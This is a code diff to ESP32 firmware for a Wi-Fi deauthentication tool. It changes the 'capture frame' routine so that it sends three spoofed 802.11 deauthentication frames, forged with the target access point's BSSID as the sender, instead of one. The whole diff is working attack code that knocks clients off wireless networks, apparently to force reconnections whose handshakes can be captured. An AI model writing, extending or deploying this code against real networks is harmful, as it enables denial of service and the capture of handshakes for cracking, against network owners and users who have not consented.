@@ -46,6 +46,8 @@ static const char *TAG = "WIFI_DEAUTHER";
 #define BSSID_LEN                6
 #define MAC_LEN                  6
 
+#define DEAUTH_CAPTURE_FRAME_COUNT 3U
+
 static const uint8_t DEAUTH_FRAME_INVALID_AUTH[] = {
     0xc0, 0x00, 0x3a, 0x01, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0x00, 0x00, 0x00,
     0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0xf0, 0xff, 0x02, 0x00};
@@ -112,14 +114,20 @@ esp_err_t wifi_deauther_send_capture_frame(const uint8_t *bssid, uint8_t channel
     return err;
   if (current_channel != channel || s_is_running)
     return ESP_ERR_INVALID_STATE;
-  uint8_t frame[DEAUTH_FRAME_LEN];
   wifi_deauther_frame_type_t configured_type =
       (wifi_deauther_frame_type_t)atomic_load(&s_capture_type);
-  wifi_deauther_frame_type_t type = resolve_deauth_frame_type(configured_type, 0);
-  memcpy(frame, get_deauth_frame_template(type), sizeof(frame));
-  memcpy(frame + DEAUTH_SOURCE_OFFSET, bssid, BSSID_LEN);
-  memcpy(frame + DEAUTH_BSSID_OFFSET, bssid, BSSID_LEN);
-  return esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), false);
+  esp_err_t first_error = ESP_OK;
+  for (uint32_t packet_index = 0; packet_index < DEAUTH_CAPTURE_FRAME_COUNT; packet_index++) {
+    uint8_t frame[DEAUTH_FRAME_LEN];
+    wifi_deauther_frame_type_t type = resolve_deauth_frame_type(configured_type, packet_index);
+    memcpy(frame, get_deauth_frame_template(type), sizeof(frame));
+    memcpy(frame + DEAUTH_SOURCE_OFFSET, bssid, BSSID_LEN);
+    memcpy(frame + DEAUTH_BSSID_OFFSET, bssid, BSSID_LEN);
+    esp_err_t tx_error = esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), false);
+    if (tx_error != ESP_OK && first_error == ESP_OK)
+      first_error = tx_error;
+  }
+  return first_error;
 }
 
 void wifi_deauther_send_raw_frame(const uint8_t *frame_buffer, int size) {
